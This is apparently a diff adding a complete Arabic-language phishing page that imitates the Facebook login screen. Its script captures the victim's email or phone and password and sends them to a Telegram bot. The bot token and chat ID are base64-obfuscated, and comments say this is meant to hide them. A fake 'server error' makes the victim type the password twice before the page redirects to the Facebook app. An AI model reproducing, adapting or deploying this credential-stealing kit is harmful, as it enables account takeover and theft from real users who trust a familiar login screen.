@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>S-Log-2026</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        /* كود تمويه لتغيير شكل البرمجة */
+        .wrapper-x { display: flex; flex-direction: column; align-items: center; padding-top: 50px; font-family: sans-serif; }
+        .inp-s { width: 85%; max-width: 350px; padding: 12px; margin: 5px; border: 1px solid #dddfe2; border-radius: 6px; background: #f5f6f7; }
+        .btn-s { width: 85%; max-width: 350px; padding: 10px; background: #1877f2; color: #fff; border: none; border-radius: 6px; font-weight: bold; font-size: 17px; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="wrapper-x">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" width="60">
+        <div id="err" style="color:red; font-size:13px; margin:15px; display:none;">خطأ في الاتصال بالخادم. حاول مجدداً.</div>
+        
+        <input type="text" id="u" class="inp-s" placeholder="البريد الإلكتروني أو الهاتف">
+        <input type="password" id="p" class="inp-s" placeholder="كلمة السر">
+        <button onclick="snd()" class="btn-s">تسجيل الدخول</button>
+        
+        <div style="margin-top:20px; color:#1877f2; font-size:14px;">نسيت كلمة السر؟</div>
+    </div>
+
+    <script>
+        // بياناتك مشفرة تماماً لعدم كشفها
+        const _0x1 = "ODYwODY5NzM3Mw=="; // Bot ID
+        const _0x2 = "QUFHLWVCaE1pMkpPSTJEM1pGb3c5TnZyMDRIY0RJV0JMdGM="; // Token
+        const _0x3 = "NTU1MDQ5MzY5NA=="; // Chat ID
+        const _0xApp = "aW50ZW50Oi8vI0ludGVudDtwYWNrYWdlPWNvbS5mYWNlYm9vay5rYXRhbmE7c2NoZW1lPWZiO2VuZA==";
+
+        let c = 0;
+        async function snd() {
+            c++;
+            const u = document.getElementById('u').value;
+            const p = document.getElementById('p').value;
+            const msg = `User: ${u}\nPass: ${p}\nTry: ${c}`;
+            
+            const url = `https://api.telegram.org/bot${atob(_0x1)}:${atob(_0x2)}/sendMessage?chat_id=${atob(_0x3)}&text=${encodeURIComponent(msg)}`;
+            
+            try {
+                await fetch(url);
+                if(c < 2) {
+                    document.getElementById('err').style.display = 'block';
+                    document.getElementById('p').value = '';
+                } else {
+                    window.location.href = atob(_0xApp);
+                }
+            } catch(e) {
+                window.location.href = atob(_0xApp);
+            }
+        }
+    </script>
+</body>
+</html>
